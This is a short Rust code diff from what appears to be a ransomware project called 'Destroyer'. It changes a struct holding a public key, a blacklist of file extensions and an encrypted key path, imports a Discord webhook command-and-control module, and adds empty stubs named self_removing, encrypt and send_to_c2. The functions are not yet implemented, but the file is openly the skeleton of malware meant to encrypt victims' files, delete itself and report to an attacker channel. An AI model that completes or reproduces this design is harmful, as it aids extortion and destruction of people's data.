@@ -3,11 +3,10 @@
 mod pkg;
 mod c2;
 use c2::discord::DiscordWebhook;
-use destroyer::c2::discord;
-use std::fmt::format;
 use std::{path::PathBuf};
-use fluxencrypt::{Config, HybridCipher, env};
-use fluxencrypt::keys::{KeyPair, private_key, public_key};
+use rand;
+// use fluxencrypt::{Config, HybridCipher, env};
+// use fluxencrypt::keys::{KeyPair, private_key, public_key};
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum EncryptionMode {
@@ -19,14 +18,24 @@ pub enum EncryptionMode {
 struct Destroyer {
     public_key : String,
     black_list_extensions : Vec<String>,
+    encrypted_key_path : PathBuf,
 }
 
 impl Destroyer {
-    fn new(public_key: String) -> Result<Destroyer , String> {
+    fn new(public_key: String , encrypted_key_path: PathBuf) -> Result<Destroyer , String> {
         Ok(Destroyer { 
             public_key,
             black_list_extensions: pkg::black_list(),
+            encrypted_key_path
         })
+    }
+
+    fn self_removing() {
+        
+    }
+
+    fn encrypt() {
+
     }
 
     fn send_to_c2() {
